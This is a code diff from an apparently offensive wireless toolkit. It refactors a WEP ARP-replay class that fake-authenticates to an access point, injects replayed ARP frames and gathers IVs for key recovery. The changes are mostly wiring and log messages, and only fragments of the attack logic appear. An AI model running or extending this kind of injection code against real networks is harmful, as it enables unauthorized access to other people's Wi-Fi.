@@ -35,35 +35,24 @@ from __future__ import annotations
 import asyncio
 import logging
 import time
-from dataclasses import dataclass, field
-from typing import Awaitable, Callable, List, Optional
+from dataclasses import dataclass
+from typing import Callable, List, Optional
 
 from wifit3.models import AccessPoint
 from wifit3.dot11 import random_client_mac, str_to_mac
 from wifit3.dot11.mac import header_len
 from wifit3.campaigns import treelog
+from wifit3.campaigns.wep.fake_auth import WepFakeAuth
 
 logger = logging.getLogger(__name__)
 
 _BROADCAST = b"\xff" * 6
 
 
-async def _always_associated() -> bool:
-    return True
-
-
 @dataclass
 class ArpReplayStats:
     injected: int = 0
     cycles: int = 0
-    last_gain: int = 0           # unique IVs gained in the last burst cycle
-    effective_pps: float = 0.0   # injected / full cycle (incl. RX window)
-    raw_pps: float = 0.0         # injected / burst-only (the hardware cap tell)
-    burst_size: int = 0          # current adaptive burst size
-    candidates_tried: int = 0
-    candidates_failed: int = 0
-    has_winner: bool = False
-    started_at: float = field(default_factory=time.time)
 
 
 class WepArpReplay:
@@ -88,9 +77,8 @@ class WepArpReplay:
         iface,
         target: AccessPoint,
         collector,
+        fake_auth: WepFakeAuth,
         source_mac: Optional[bytes] = None,
-        ensure_associated: Optional[Callable[[], Awaitable[bool]]] = None,
-        request_reauth: Optional[Callable[[], None]] = None,
         log_callback: Optional[Callable[[str], None]] = None,
     ):
         self.iface = iface
@@ -99,8 +87,7 @@ class WepArpReplay:
         self.bssid_bytes = str_to_mac(target.bssid)
         self.source_mac = source_mac or random_client_mac()
         self.collector = collector
-        self._ensure_associated = ensure_associated or _always_associated
-        self._request_reauth = request_reauth or (lambda: None)
+        self.fake_auth = fake_auth
         self._log = log_callback or (lambda _m: None)
 
         self.stats = ArpReplayStats()
@@ -165,8 +152,8 @@ class WepArpReplay:
         return self.stats
 
     def pause(self) -> None:
-        """Halt TX without tearing down, for the frag/chopchop sub-modes that
-        need exclusive use of the radio."""
+        """Halt TX without tearing down, for the chopchop sub-mode that
+        needs exclusive use of the radio."""
         self._paused = True
 
     def resume(self) -> None:
@@ -198,12 +185,7 @@ class WepArpReplay:
         self._trial_started = time.time()
         self._stall_started = 0.0
         self._reauth_requested = False
-        if cand is not self._winner:
-            self.stats.candidates_tried += 1
-        self._log(
-            f"[bold green]ARP Replay:[/bold green] Testing candidate packet "
-            f"({len(cand)} B)…"
-        )
+        self._log(treelog.branch(f"testing ARP ({len(cand)} B)…"))
 
     # ---- Replay loop --------------------------------------------------------
 
@@ -229,7 +211,7 @@ class WepArpReplay:
                         self._begin_trial(cand)
 
                 # We have something to send, now (lazily) associate.
-                if not await self._ensure_associated():
+                if not await self.fake_auth.ensure_associated():
                     self._set_state("waiting-auth")
                     await asyncio.sleep(0.3)
                     continue
@@ -292,7 +274,6 @@ class WepArpReplay:
             self._failed.add(cand)
             self._current = None
             return 0
-        ivs_before = self.collector.unique_count(self.bssid)
         echoes_before = self._echoes
         t0 = time.time()
         sent = 0
@@ -312,11 +293,6 @@ class WepArpReplay:
         await asyncio.sleep(max(0.0, self._WINDOW_S - send_dt))  # listen: RX airtime for the echoes
         window_dt = max(1e-3, time.time() - t0)
         self.stats.cycles += 1
-        self.stats.raw_pps = sent / send_dt           # card's burst speed
-        self.stats.effective_pps = sent / window_dt   # over the full window
-        self.stats.burst_size = sent
-        gain = self.collector.unique_count(self.bssid) - ivs_before
-        self.stats.last_gain = gain
         echo_gain = self._echoes - echoes_before
         self._last_echo_rate = echo_gain / window_dt  # the controller's objective
         return echo_gain
@@ -338,12 +314,11 @@ class WepArpReplay:
             stalled = now - self._stall_started
             if stalled > self._STALL_REAUTH_AFTER and not self._reauth_requested:
                 self._reauth_requested = True
-                self._request_reauth()
-                self._log("[yellow]ARP replay stalled: re-authenticating[/yellow]")
+                self.fake_auth.request_reauth()
+                self._log(treelog.branch(treelog.on_orange("Replay stalled") + " [dim](re-authenticating)[/dim]"))
             if stalled > self._STALL_DEMOTE_AFTER:
                 self._winner = None
                 self._current = None
-                self.stats.has_winner = False
                 self._reset_rate_search()   # don't leave the next search pinned at a high rate
             return
 
@@ -351,25 +326,15 @@ class WepArpReplay:
         self._set_state("testing")
         if self._trial_gain >= self._MIN_TRIAL_GAIN:
             self._winner = self._current
-            self.stats.has_winner = True
             self._failed.discard(self._current)
-            self._log(treelog.branch_ok(
-                f"Candidate packet ({len(self._current)} B) is "
-                "[bold green]replayable[/bold green]"
-            ))
-            self._log(treelog.leaf_ok(
-                "[bold green]ARP Replaying now[/bold green] [dim]for IVs[/dim]"
-            ))
+            self._log(treelog.branch("[green]replayable[/green]: replaying for IVs"))
         elif (time.time() - self._trial_started) >= self._TRIAL_WINDOW:
             failed_len = len(self._current)
             self._failed.add(self._current)
             self._failed_at = time.time()
-            self.stats.candidates_failed = len(self._failed)
             self._current = None
-            self._log(treelog.leaf_fail(
-                f"[yellow]failed to replay ({failed_len} B)[/yellow] "
-                "[dim](AP never echoed it)[/dim]"
-            ))
+            self._log(treelog.branch(treelog.on_orange("Not replayable")
+                                     + f" [dim]({failed_len} B; AP never echoed it)[/dim]"))
 
     def _reset_rate_search(self) -> None:
         """Reset the rate controller to its start state. Used by start() and on winner-demote so a
@@ -424,5 +389,5 @@ class WepArpReplay:
             return
         self._last_state = state
         if state == "waiting-arp":
-            self._log("[bold green]ARP Replay:[/bold green] waiting for ARP")
+            self._log(treelog.branch("waiting for an ARP to replay"))
 
